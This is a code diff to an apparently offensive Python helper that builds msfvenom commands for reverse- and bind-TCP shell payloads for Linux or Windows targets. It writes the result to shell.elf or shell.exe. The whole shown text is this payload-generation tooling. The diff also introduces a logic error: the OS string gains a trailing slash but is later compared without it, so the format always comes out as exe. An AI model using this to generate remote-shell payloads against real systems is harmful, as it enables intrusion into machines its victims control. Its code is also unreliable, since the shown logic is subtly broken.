@@ -72,12 +72,15 @@ def get_ip(interface):
 # Step 1: Choose target operating system.
 options = ["linux", "windows"]
 choice = user_choice(options, "Enter your choice: ")
-operating_system = options[choice]
+operating_system = options[choice]+"/"
 
-# Step 2: Choose target architecture.
-options = ["x64", "x86"]
-choice = user_choice(options, "Enter your choice: ")
-architecture = options[choice]
+# Step 2: Choose target architecture if linux is used, otherwise Windows CMD is used.
+if operating_system == "linux/":
+    options = ["x64", "x86"]
+    choice = user_choice(options, "Enter your choice: ")
+    architecture = options[choice]+"/"
+else:
+    architecture = ""
 
 # Step 3: Choose payload type.
 options = ["shell_reverse_tcp", "shell_bind_tcp"]
@@ -97,8 +100,14 @@ for index, item in enumerate(options, start=1):
 choice = user_choice(options, "Choose your interface: ")
 ip = get_ip(options[choice])
 
+# Step 6: Chosoe file format output based on operating system chosen
+if operating_system == "linux":
+    file_format = "elf"
+else:
+    file_format = "exe"
+
 # Build the final msfvenom with the selected operating system, architecture, payload, host, and port and output file.
-command = f"msfvenom -p {operating_system}/{architecture}/{payload} RHOST={ip} LPORT={port} -f elf > shell.elf"
+command = f"msfvenom -p {operating_system}{architecture}{payload} RHOST={ip} LPORT={port} -f {file_format} > shell.{file_format}"
 
 print("Generating shell...")
 
